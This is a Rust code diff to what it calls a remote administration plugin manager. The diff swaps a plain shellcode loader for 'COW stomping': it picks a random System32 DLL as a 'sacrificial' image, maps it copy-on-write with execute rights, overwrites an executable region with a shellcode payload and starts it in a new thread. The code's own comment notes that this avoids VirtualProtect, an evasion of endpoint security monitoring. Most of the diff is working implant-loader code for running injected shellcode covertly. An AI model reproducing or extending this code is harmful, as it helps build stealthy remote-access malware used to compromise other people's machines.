@@ -10,6 +10,7 @@ pub type MessageHandler = extern "C" fn(action_id: u16, data: *const u8, len: us
 pub struct HostState {
     pub response_sender: mpsc::Sender<ClientResponse>,
     pub handlers: std::sync::RwLock<std::collections::HashMap<u16, MessageHandler>>,
+    pub shutdown_flag: std::sync::atomic::AtomicBool,
 }
 
 /// Concept of what the C/C++ shellcode would receive
@@ -21,29 +22,38 @@ pub struct HostInterface {
     pub log_info: extern "C" fn(state: *mut c_void, msg: *const std::ffi::c_char),
     pub register_message_handler:
         extern "C" fn(state: *mut c_void, plugin_id: u16, handler: MessageHandler),
+    pub is_shutdown_requested: extern "C" fn(state: *mut c_void) -> bool,
 }
 
 extern "C" fn impl_send_response(state: *mut c_void, plugin_id: u16, data: *const u8, len: usize) {
     if state.is_null() {
         return;
     }
-    let host_state = unsafe { &*(state as *const HostState) };
 
-    let payload = if data.is_null() || len == 0 {
-        None
-    } else {
-        Some(unsafe { std::slice::from_raw_parts(data, len) }.to_vec())
-    };
+    let mut payload: Option<Vec<u8>> = None;
+    let payload_result = microseh::try_seh(|| {
+        if !data.is_null() && len > 0 {
+            payload = Some(unsafe { std::slice::from_raw_parts(data, len) }.to_vec());
+        }
+    });
 
-    let response = ClientResponse {
-        origin_plugin_id: plugin_id,
-        status: ResponseStatus::Success,
-        message: None,
-        data: payload,
-    };
+    match payload_result {
+        Ok(_) => {
+            let host_state = unsafe { &*(state as *const HostState) };
+            let response = ClientResponse {
+                origin_plugin_id: plugin_id,
+                status: ResponseStatus::Success,
+                message: None,
+                data: payload,
+            };
 
-    if let Err(e) = host_state.response_sender.try_send(response) {
-        tracing::warn!("Failed to send dynamic plugin response: {}", e);
+            if let Err(e) = host_state.response_sender.try_send(response) {
+                tracing::warn!("Failed to send dynamic plugin response: {}", e);
+            }
+        }
+        Err(e) => {
+            tracing::error!("Hardware Exception caught during send_response for plugin {}: {:?}", plugin_id, e);
+        }
     }
 }
 
@@ -51,8 +61,25 @@ extern "C" fn impl_log_info(_state: *mut c_void, msg: *const std::ffi::c_char) {
     if msg.is_null() {
         return;
     }
-    if let Ok(m) = unsafe { std::ffi::CStr::from_ptr(msg) }.to_str() {
-        tracing::info!("[Plugin] {}", m);
+    
+    let mut log_msg: Option<String> = None;
+    let msg_result = microseh::try_seh(|| {
+        if let Ok(m) = unsafe { std::ffi::CStr::from_ptr(msg) }.to_str() {
+            log_msg = Some(m.to_string());
+        }
+    });
+
+    match msg_result {
+        Ok(_) => {
+            if let Some(m) = log_msg {
+                tracing::info!("[Plugin] {}", m);
+            } else {
+                tracing::warn!("Failed to convert log message to string.");
+            }
+        }
+        Err(e) => {
+            tracing::error!("Hardware Exception caught during log_info: {:?}", e);
+        }
     }
 }
 
@@ -73,6 +100,14 @@ extern "C" fn impl_register_message_handler(
         );
         handlers.insert(plugin_id, handler);
     }
+}
+
+extern "C" fn impl_is_shutdown_requested(state: *mut c_void) -> bool {
+    if state.is_null() {
+        return true; // Safety default
+    }
+    let host_state = unsafe { &*(state as *const HostState) };
+    host_state.shutdown_flag.load(std::sync::atomic::Ordering::Relaxed)
 }
 
 /// The base trait for all remote administration plugins.
@@ -142,6 +177,7 @@ impl PluginManager {
             host_state: Arc::new(HostState {
                 response_sender,
                 handlers: std::sync::RwLock::new(std::collections::HashMap::new()),
+                shutdown_flag: std::sync::atomic::AtomicBool::new(false),
             }),
             streaming_active: Arc::new(StreamingState::new()),
         }
@@ -201,14 +237,18 @@ impl PluginManager {
         name: &'static str,
         payload: &[u8],
     ) -> Result<()> {
+        use windows::Win32::Foundation::{HANDLE, CloseHandle, GENERIC_READ};
+        use windows::Win32::Storage::FileSystem::{CreateFileA, FILE_SHARE_READ, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL};
         use windows::Win32::System::Memory::{
-            MEM_COMMIT, MEM_RELEASE, MEM_RESERVE, PAGE_EXECUTE_READ, PAGE_PROTECTION_FLAGS,
-            PAGE_READWRITE, VirtualAlloc, VirtualFree, VirtualProtect,
+            CreateFileMappingA, MapViewOfFile, UnmapViewOfFile, PAGE_EXECUTE_WRITECOPY, FILE_MAP_COPY, FILE_MAP_EXECUTE,
+            VirtualQuery, MEMORY_BASIC_INFORMATION, PAGE_EXECUTE_READ, PAGE_PROTECTION_FLAGS, MEMORY_MAPPED_VIEW_ADDRESS
         };
         use windows::Win32::System::Threading::CreateThread;
+        
+        const SEC_IMAGE: u32 = 0x1000000;
 
         tracing::info!(
-            "Starting in-memory PIC execution for plugin: {} (ID: {})",
+            "Starting COW Section Mapping execution for plugin: {} (ID: {})",
             name,
             id
         );
@@ -216,23 +256,101 @@ impl PluginManager {
         unsafe {
             let size = payload.len();
 
-            let addr = VirtualAlloc(None, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-
-            if addr.is_null() {
-                return Err(anyhow::anyhow!("VirtualAlloc failed to allocate memory"));
+            let mut selected_dll_name = String::from("xpsservices.dll");
+            
+            // Dynamically search for a candidate DLL in System32
+            if let Ok(system32) = std::fs::read_dir("C:\\Windows\\System32") {
+                let mut candidates = Vec::new();
+                for entry in system32.flatten() {
+                    let path = entry.path();
+                    if let Some(ext) = path.extension() {
+                        if ext.to_string_lossy().eq_ignore_ascii_case("dll") {
+                            if let Ok(metadata) = entry.metadata() {
+                                let file_size = metadata.len() as usize;
+                                // Need something significantly larger than the payload, but not massive (e.g. < 15MB)
+                                if file_size > size * 2 && file_size < 15_000_000 {
+                                    if let Some(name) = path.file_name() {
+                                        candidates.push(name.to_string_lossy().to_string());
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+                
+                if !candidates.is_empty() {
+                    let time_now = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).unwrap_or_default().as_millis() as usize;
+                    let idx = (time_now + id as usize) % candidates.len();
+                    selected_dll_name = candidates[idx].clone();
+                }
             }
 
-            std::ptr::copy_nonoverlapping(payload.as_ptr(), addr.cast::<u8>(), size);
+            tracing::info!("Selected sacrificial DLL for COW stomping: {}", selected_dll_name);
+            let full_path = format!("C:\\Windows\\System32\\{}\0", selected_dll_name);
+            let pcstr_dll_name = windows::core::PCSTR(full_path.as_ptr());
 
-            let mut old_protect = PAGE_PROTECTION_FLAGS(0);
-            let protect_res = VirtualProtect(addr, size, PAGE_EXECUTE_READ, &raw mut old_protect);
+            let h_file = CreateFileA(
+                pcstr_dll_name,
+                GENERIC_READ.0,
+                FILE_SHARE_READ,
+                None,
+                OPEN_EXISTING,
+                FILE_ATTRIBUTE_NORMAL,
+                HANDLE::default()
+            );
 
-            if protect_res.is_err() {
-                let _ = VirtualFree(addr, 0, MEM_RELEASE);
-                return Err(anyhow::anyhow!(
-                    "VirtualProtect failed to change memory permissions"
-                ));
+            if h_file.is_err() {
+                return Err(anyhow::anyhow!("CreateFileA failed on sacrificial DLL"));
             }
+            let h_file = h_file.unwrap();
+
+            let protect = PAGE_PROTECTION_FLAGS(PAGE_EXECUTE_WRITECOPY.0 | SEC_IMAGE);
+            let h_map = CreateFileMappingA(h_file, None, protect, 0, 0, None);
+            let _ = CloseHandle(h_file);
+
+            if h_map.is_err() {
+                return Err(anyhow::anyhow!("CreateFileMappingA failed"));
+            }
+            let h_map = h_map.unwrap();
+
+            let addr = MapViewOfFile(h_map, FILE_MAP_COPY | FILE_MAP_EXECUTE, 0, 0, 0);
+            let _ = CloseHandle(h_map);
+
+            if addr.Value.is_null() {
+                return Err(anyhow::anyhow!("MapViewOfFile failed"));
+            }
+
+            let addr_ptr = addr.Value;
+            let mut target_addr: *mut c_void = std::ptr::null_mut();
+            let mut current_addr = addr_ptr as usize;
+
+            loop {
+                let mut mbi = MEMORY_BASIC_INFORMATION::default();
+                let vq_res = VirtualQuery(
+                    Some(current_addr as *const c_void),
+                    &mut mbi,
+                    std::mem::size_of::<MEMORY_BASIC_INFORMATION>(),
+                );
+
+                if vq_res == 0 || mbi.AllocationBase != addr_ptr {
+                    break;
+                }
+
+                if (mbi.Protect == PAGE_EXECUTE_READ || mbi.Protect == PAGE_EXECUTE_WRITECOPY) && mbi.RegionSize >= size {
+                    target_addr = mbi.BaseAddress;
+                    break;
+                }
+
+                current_addr += mbi.RegionSize;
+            }
+
+            if target_addr.is_null() {
+                let _ = UnmapViewOfFile(MEMORY_MAPPED_VIEW_ADDRESS { Value: addr_ptr });
+                return Err(anyhow::anyhow!("Could not find a suitable executable region in mapped DLL"));
+            }
+
+            // Write payload directly via COW - no VirtualProtect needed!
+            std::ptr::copy_nonoverlapping(payload.as_ptr(), target_addr.cast::<u8>(), size);
 
             let state_ptr = Arc::into_raw(self.host_state.clone()) as *mut c_void;
             let host_interface = Box::new(HostInterface {
@@ -240,11 +358,12 @@ impl PluginManager {
                 send_response: impl_send_response,
                 log_info: impl_log_info,
                 register_message_handler: impl_register_message_handler,
+                is_shutdown_requested: impl_is_shutdown_requested,
             });
             let interface_ptr = Box::into_raw(host_interface);
 
             type ThreadStartRoutine = unsafe extern "system" fn(*mut c_void) -> u32;
-            let entry_point: ThreadStartRoutine = std::mem::transmute(addr);
+            let entry_point: ThreadStartRoutine = std::mem::transmute(target_addr);
 
             let thread_handle = CreateThread(
                 None,
@@ -257,14 +376,14 @@ impl PluginManager {
 
             if let Ok(handle) = thread_handle {
                 tracing::info!(
-                    "Successfully injected and executed PIC plugin '{}' at {:?}",
+                    "Successfully mapped and executed PIC plugin '{}' via COW at {:?}",
                     name,
-                    addr
+                    target_addr
                 );
                 self.dynamic_wrappers.insert(
                     id,
                     DynamicPluginWrapper {
-                        base_address: addr,
+                        base_address: addr_ptr,
                         interface_ptr,
                         state_ptr,
                         thread_handle: handle,
@@ -272,7 +391,7 @@ impl PluginManager {
                 );
                 Ok(())
             } else {
-                let _ = VirtualFree(addr, 0, MEM_RELEASE);
+                let _ = UnmapViewOfFile(MEMORY_MAPPED_VIEW_ADDRESS { Value: addr_ptr });
                 let _ = Box::from_raw(interface_ptr);
                 let _ = Arc::from_raw(state_ptr as *const HostState);
                 Err(anyhow::anyhow!("CreateThread failed"))
@@ -306,8 +425,13 @@ impl Drop for DynamicPluginWrapper {
         #[cfg(windows)]
         let thread_exited = unsafe {
             use windows::Win32::Foundation::{CloseHandle, WAIT_OBJECT_0};
-            use windows::Win32::System::Memory::{MEM_RELEASE, VirtualFree};
             use windows::Win32::System::Threading::WaitForSingleObject;
+            use windows::Win32::System::Memory::{UnmapViewOfFile, MEMORY_MAPPED_VIEW_ADDRESS};
+
+            if !self.state_ptr.is_null() {
+                let host_state = &*(self.state_ptr as *const HostState);
+                host_state.shutdown_flag.store(true, std::sync::atomic::Ordering::SeqCst);
+            }
 
             // Wait up to 5 seconds for the plugin thread to exit before freeing its memory.
             const TIMEOUT_MS: u32 = 5_000;
@@ -316,7 +440,7 @@ impl Drop for DynamicPluginWrapper {
 
             if exited {
                 let _ = CloseHandle(self.thread_handle);
-                let _ = VirtualFree(self.base_address, 0, MEM_RELEASE);
+                let _ = UnmapViewOfFile(MEMORY_MAPPED_VIEW_ADDRESS { Value: self.base_address });
             } else {
                 tracing::error!(
                     "Dynamic plugin thread did not exit within {}ms — leaking resources to prevent Use-After-Free crash",
